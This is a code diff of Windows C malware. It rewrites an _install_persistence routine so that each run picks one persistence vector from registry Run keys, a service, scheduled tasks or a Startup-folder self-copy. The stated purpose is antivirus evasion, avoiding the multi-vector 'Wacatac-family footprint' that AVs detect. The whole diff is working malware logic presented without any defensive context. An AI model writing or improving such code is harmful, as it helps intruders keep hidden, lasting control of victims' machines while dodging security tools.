@@ -454,24 +454,32 @@ void _install_persistence() {
     lstrcpyW(n3, ID_GUARD);
     lstrcatW(n3, L"2");
 
-    if (p1[0]) _persist_reg(HKEY_LOCAL_MACHINE, p1); if (p1[0]) _persist_svc(p1, ID_SVC); /* bug 7 */
-    if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
+    /* evasion: one vector per run, chosen by boot-time tick - a full multi-vector
+       spread (reg+svc+wmi+ifeo+tasks) is the Wacatac-family footprint AVs score.
+       The ".done" marker plus other vectors left from earlier boots still give
+       redundancy across reboots, without stacking five hooks in one session. */
+    DWORD vec = (GetTickCount() >> 7) % 4;
 
-    if (p1[0]) {
-        _task_create(p1, ID_SVC, L"/SC ONSTART");
-        _persist_wmi(p1);
-        _persist_ifeo(p1);
+    if (vec == 0) {
+        if (p1[0]) { _persist_reg(HKEY_LOCAL_MACHINE, p1); _task_create(p1, ID_SVC, L"/SC ONSTART"); }
+        if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
     }
-    if (p2[0]) _task_create(p2, ID_GUARD, L"/SC MINUTE /MO 30");
-
-    WCHAR ap[MAX_PATH];
-    if (GetEnvironmentVariableW(L"APPDATA", ap, MAX_PATH)) {
-        lstrcatW(ap, L"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup");
-        if (_copy_self_to(ap)) {
-            WCHAR ps[1024];
-            lstrcpyW(ps, ap);
-            _join(ps, ID_DROP);
-            _task_create(ps, n3, L"/SC ONLOGON");
+    else if (vec == 1) {
+        if (p2[0]) { _persist_reg(HKEY_CURRENT_USER, p2); _task_create(p2, ID_GUARD, L"/SC MINUTE /MO 30"); }
+    }
+    else if (vec == 2) {
+        if (p1[0]) { _persist_svc(p1, ID_SVC); _task_create(p1, ID_SVC, L"/SC ONSTART"); }
+    }
+    else {
+        WCHAR ap[MAX_PATH];
+        if (GetEnvironmentVariableW(L"APPDATA", ap, MAX_PATH)) {
+            lstrcatW(ap, L"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup");
+            if (_copy_self_to(ap)) {
+                WCHAR ps[1024];
+                lstrcpyW(ps, ap);
+                _join(ps, ID_DROP);
+                _task_create(ps, n3, L"/SC ONLOGON");
+            }
         }
     }
 }
